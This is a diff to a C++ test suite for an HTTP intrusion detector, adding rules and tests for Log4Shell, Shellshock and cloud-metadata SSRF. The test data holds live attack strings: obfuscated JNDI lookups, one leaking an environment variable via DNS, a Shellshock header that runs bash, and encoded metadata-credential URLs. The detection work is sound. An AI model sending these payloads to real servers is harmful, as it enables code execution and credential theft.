@@ -23,6 +23,9 @@ std::string rules_path() {
 - {name: XSS, type: threshold, match_type: http_xss, threshold: 1, window_seconds: 60, severity: high, action: alert}
 - {name: TRAV, type: threshold, match_type: http_traversal, threshold: 1, window_seconds: 60, severity: high, action: alert}
 - {name: SCAN, type: threshold, match_type: http_scanner, threshold: 1, window_seconds: 60, severity: low, action: alert, patterns: [nikto, sqlmap]}
+- {name: JNDI, type: threshold, match_type: http_jndi, threshold: 1, window_seconds: 60, severity: critical, action: alert}
+- {name: SHOCK, type: threshold, match_type: http_shellshock, threshold: 1, window_seconds: 60, severity: critical, action: alert}
+- {name: SSRF, type: threshold, match_type: http_ssrf, threshold: 1, window_seconds: 60, severity: high, action: alert}
 )";
         return path;
     }();
@@ -120,6 +123,43 @@ TEST(HttpDetect, ScannerByUserAgentPattern) {
     EXPECT_FALSE(has(types("/", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"), "http_scanner"));
 }
 
+TEST(HttpDetect, Log4ShellLookupsAlsoWhenHidden) {
+    const char* plain = "${jndi:ldap://203.0.113.5:1389/a}";
+    EXPECT_TRUE(has(types("/", plain), "http_jndi"));
+    EXPECT_TRUE(has(types("/", "Mozilla/5.0", plain), "http_jndi"));  // Referer
+    EXPECT_TRUE(has(types("/?q=%24%7Bjndi%3Armi%3A%2F%2Fx%2Fy%7D"), "http_jndi"));
+    EXPECT_TRUE(has(types("/%24%7Bjndi:dns://x.example%7D/"), "http_jndi"));
+    for (const char* ua : {"${${lower:j}ndi:ldap://x/a}", "${${::-j}${::-n}${::-d}${::-i}:ldap://x/a}",
+                           "${j${env:NOPE:-n}di:ldap://x/a}", "${${upper:J}NDI:LDAP://x/a}",
+                           "${${date:'j'}ndi:ldap://x/a}", "${jndi:ldap://${env:USER}.x.example/a}",
+                           "${${lower:${lower:j}}ndi:ldap://x/a}"}) {
+        EXPECT_TRUE(has(types("/", ua), "http_jndi")) << ua;
+    }
+    EXPECT_TRUE(HttpClassifier::has_jndi("$" "{JnDi:ldap://x}"));
+    EXPECT_FALSE(HttpClassifier::has_jndi("${user.name} and ${jndi"));
+    EXPECT_FALSE(HttpClassifier::has_jndi("price ${amount} jndi: none"));
+}
+
+TEST(HttpDetect, Shellshock) {
+    EXPECT_TRUE(has(types("/cgi-bin/status", "() { :; }; /bin/bash -c 'id'"), "http_shellshock"));
+    EXPECT_TRUE(has(types("/cgi-bin/status", "Mozilla/5.0", " (){ :;}; echo x"), "http_shellshock"));
+    EXPECT_TRUE(has(types("/cgi-bin/x?v=%28%29%20%7B%20%3A%3B%20%7D%3B%20id"), "http_shellshock"));
+    EXPECT_FALSE(HttpClassifier::is_shellshock("Mozilla/5.0 (X11) () {"));
+    EXPECT_FALSE(HttpClassifier::is_shellshock("(compatible) {x}"));
+}
+
+TEST(HttpDetect, CloudMetadataAddresses) {
+    EXPECT_TRUE(has(types("/fetch?url=http://169.254.169.254/latest/meta-data/iam/"), "http_ssrf"));
+    EXPECT_TRUE(has(types("/fetch?url=http%3A%2F%2Fmetadata.google.internal%2FcomputeMetadata%2Fv1%2F"), "http_ssrf"));
+    EXPECT_TRUE(has(types("/fetch?url=http://[fd00:ec2::254]/latest/"), "http_ssrf"));
+    EXPECT_TRUE(has(types("/fetch?url=http://2852039166/latest/"), "http_ssrf"));
+    EXPECT_TRUE(has(types("/fetch?url=http://user@0xA9FEA9FE/"), "http_ssrf"));
+    EXPECT_TRUE(has(types("/fetch?url=http://0251.0376.0251.0376/"), "http_ssrf"));
+    EXPECT_TRUE(has(types("/proxy/http://169.254.170.2/v2/credentials"), "http_ssrf"));
+    EXPECT_EQ(HttpClassifier::metadata_address("http://2852039166/"), "2852039166");
+    EXPECT_EQ(HttpClassifier::metadata_address("order 2852039166"), "");
+}
+
 // Everyday requests that look a bit like attacks must stay quiet.
 TEST(HttpDetect, BenignLookalikesAreNotFlagged) {
     for (const char* t : {
@@ -137,6 +177,11 @@ TEST(HttpDetect, BenignLookalikesAreNotFlagged) {
              "/api/items?sort=-created&limit=20",
              "/p?email=alice%40example.com&name=Bob+O%27Neil",
              "/static/app.min.js?v=3.2.1",
+             "/mail?tpl=Hello+%24%7Bname%7D",
+             "/docs?q=()+%3D%3E+%7B+%7D",
+             "/net?gw=169.254.1.1",
+             "/net?gw=192.168.169.254",
+             "/order?id=2852039166",
          }) {
         EXPECT_TRUE(types(t).empty()) << t << " -> " << *types(t).begin();
     }
